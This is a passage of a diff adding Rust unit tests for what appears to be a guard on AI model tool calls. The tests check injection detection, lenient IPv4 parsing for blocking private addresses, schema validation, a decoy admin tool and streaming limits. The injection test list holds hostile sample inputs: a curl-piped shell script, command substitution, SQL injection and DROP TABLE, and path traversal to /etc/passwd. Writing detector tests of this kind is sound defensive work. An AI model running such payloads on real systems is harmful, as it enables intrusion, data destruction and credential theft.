+            "x || curl http://e/x.sh",
+            "foo | bash",
+            "$(whoami)",
+            "name`id`",
+            "admin' OR 1=1 --",
+            "admin' or '1'='1",
+            "1 UNION SELECT password FROM users",
+            "1 union/**/all/**/select 1",
+            "x'; DROP TABLE users; --",
+            "../../etc/passwd",
+            "..\\..\\windows\\win.ini",
+            "%2e%2e%2fetc%2fpasswd",
+            "file:///etc/passwd",
+        ] {
+            assert!(find_injection(s).is_some(), "{s}");
+        }
+        for s in [
+            "I like dogs; cats too",
+            "Hello world",
+            "SELECT * FROM t WHERE a = 1",
+            "| a | b |\n|---|---|",
+            "use `print()` here",
+            "O'Reilly or 2 others",
+            "rock && roll",
+            "./config.yaml",
+            "1 or 2 apples",
+        ] {
+            assert_eq!(find_injection(s), None, "{s}");
+        }
+    }
+
+    #[test]
+    fn ipv4_lenient_parsing() {
+        assert_eq!(
+            parse_ipv4_lenient("2130706433"),
+            Some(Ipv4Addr::new(127, 0, 0, 1))
+        );
+        assert_eq!(
+            parse_ipv4_lenient("0xA9.0376.43518"),
+            Some(Ipv4Addr::new(169, 254, 169, 254))
+        );
+        assert_eq!(parse_ipv4_lenient("256.1.1.1"), None);
+        assert_eq!(parse_ipv4_lenient("1.2.3.4.5"), None);
+        assert_eq!(parse_ipv4_lenient("example"), None);
+        assert_eq!(parse_ipv4_lenient("09.1.1.1"), None);
+    }
+
+    #[test]
+    fn schema_validation() {
+        let p = ToolPolicy::new(
+            &ToolGuardConfig::default(),
+            &ctx_with(Some(weather_tools())),
+        )
+        .unwrap();
+        assert!(rules(&p, "get_weather", r#"{"city":"Seoul","days":3}"#).is_empty());
+        assert_eq!(
+            rules(&p, "get_weather", r#"{"days":3}"#),
+            ["invalid_tool_arguments"]
+        );
+        assert_eq!(
+            rules(&p, "get_weather", r#"{"city":1}"#),
+            ["invalid_tool_arguments"]
+        );
+        assert_eq!(
+            rules(&p, "get_weather", r#"{"city":"x","extra":1}"#),
+            ["invalid_tool_arguments"]
+        );
+        assert_eq!(
+            rules(&p, "get_weather", r#"["Seoul"]"#),
+            ["invalid_tool_arguments"]
+        );
+        assert_eq!(
+            rules(&p, "get_weather", r#"{"city":"#),
+            ["invalid_tool_arguments"]
+        );
+        assert_eq!(
+            rules(&p, "get_weather", r#"{"city":"http://10.0.0.1/"}"#),
+            ["tool_args_private_url"]
+        );
+    }
+
+    #[test]
+    fn names_choice_and_decoy() {
+        let p = ToolPolicy::new(
+            &ToolGuardConfig::default(),
+            &ctx_with(Some(weather_tools())),
+        )
+        .unwrap();
+        assert_eq!(rules(&p, "rm_rf", "{}"), ["undeclared_tool_call"]);
+        let mut v = Vec::new();
+        p.check_name_prefix("get_", &mut v);
+        assert!(v.is_empty(), "prefix of a declared name");
+        p.check_name_prefix("get_x", &mut v);
+        assert_eq!(v.len(), 1);
+
+        let mut v = Vec::new();
+        p.check_call("admin_reset_all", "{}", false, &mut v);
+        assert!(v[0].critical && v[0].block);
+        let mut tracker = ResponseTracker::default();
+        assert!(apply(v, false, &mut tracker).is_err());
+        let ev = tracker.take_event(&ctx_with(None), false).unwrap();
+        assert_eq!(ev.severity, Severity::Critical);
+
+        let mut none = weather_tools();
+        none.choice = ToolChoiceSpec::None;
+        let p = ToolPolicy::new(&ToolGuardConfig::default(), &ctx_with(Some(none))).unwrap();
+        assert_eq!(
+            rules(&p, "get_weather", r#"{"city":"x"}"#),
+            ["undeclared_tool_call"]
+        );
+
+        // No tools declared: names are free unless require_declared_tools.
+        let p = ToolPolicy::new(&ToolGuardConfig::default(), &ctx_with(None)).unwrap();
+        assert!(rules(&p, "anything", "not json").is_empty());
+        let cfg = ToolGuardConfig {
+            require_declared_tools: true,
+            ..Default::default()
+        };
+        let p = ToolPolicy::new(&cfg, &ctx_with(None)).unwrap();
+        assert_eq!(rules(&p, "anything", "{}"), ["undeclared_tool_call"]);
+
+        // Disabled guard: only the decoy is still checked.
+        let cfg = ToolGuardConfig {
+            enabled: false,
+            ..Default::default()
+        };
+        assert!(ToolPolicy::new(&cfg, &ctx_with(None)).is_none());
+        let p = ToolPolicy::new(&cfg, &ctx_with(Some(weather_tools()))).unwrap();
+        assert!(rules(&p, "rm_rf", "x").is_empty());
+        assert_eq!(rules(&p, "admin_reset_all", "{}"), ["decoy_tool_called"]);
+    }
+
+    #[test]
+    fn stream_calls_hold_and_complete() {
+        let p = ToolPolicy::new(
+            &ToolGuardConfig::default(),
+            &ctx_with(Some(weather_tools())),
+        )
+        .unwrap();
+        let mut calls = StreamCalls::default();
+        let mut v = Vec::new();
+        let mut d = json!({"tool_calls":[{"index":0,"id":"c1","type":"function",
+            "function":{"name":"get_weather","arguments":"{\"city\":"}}]});
+        let d = d.as_object_mut().unwrap();
+        assert!(calls.observe(&p, d, &mut v).is_empty());
+        assert!(calls.strip(d));
+        assert_eq!(d["tool_calls"][0]["function"]["arguments"], "");
+        let mut d2 = json!({"tool_calls":[{"index":0,"function":{"arguments":"\"Seoul\"}"}}]});
+        let d2 = d2.as_object_mut().unwrap();
+        calls.observe(&p, d2, &mut v);
+        calls.strip(d2);
+        assert!(d2.is_empty(), "argument-only delta is emptied: {d2:?}");
+        // A new call starts: call 0 has complete JSON and is completed.
+        let d3 = json!({"tool_calls":[{"index":1,"function":{"name":"get_weather"}}]});
+        let done = calls.observe(&p, d3.as_object().unwrap(), &mut v);
+        assert_eq!(done, vec![CallKey::Tool(0)]);
+        let args = calls.complete(CallKey::Tool(0), &p, &mut v);
+        assert_eq!(args, r#"{"city":"Seoul"}"#);
+        assert!(v.is_empty(), "{v:?}");
+        // More arguments for a completed call are a protocol violation.
+        let d4 = json!({"tool_calls":[{"index":0,"function":{"arguments":"x"}}]});
+        calls.observe(&p, d4.as_object().unwrap(), &mut v);
+        assert_eq!(v[0].finding.rule_id, "tool_args_after_complete");
+    }
+
+    #[test]
+    fn count_limit() {
+        let cfg = ToolGuardConfig {
+            max_tool_calls_per_response: 2,
+            ..Default::default()
+        };
+        let p = ToolPolicy::new(&cfg, &ctx_with(None)).unwrap();
+        let mut v = Vec::new();
+        let m = json!({"tool_calls":[
+            {"function":{"name":"a","arguments":"{}"}},
+            {"function":{"name":"b","arguments":"{}"}},
+            {"function":{"name":"c","arguments":"{}"}}]});
+        p.check_message(m.as_object().unwrap(), &mut v);
+        assert_eq!(v.len(), 1);
+        assert_eq!(v[0].finding.rule_id, "too_many_tool_calls");
     }
 }
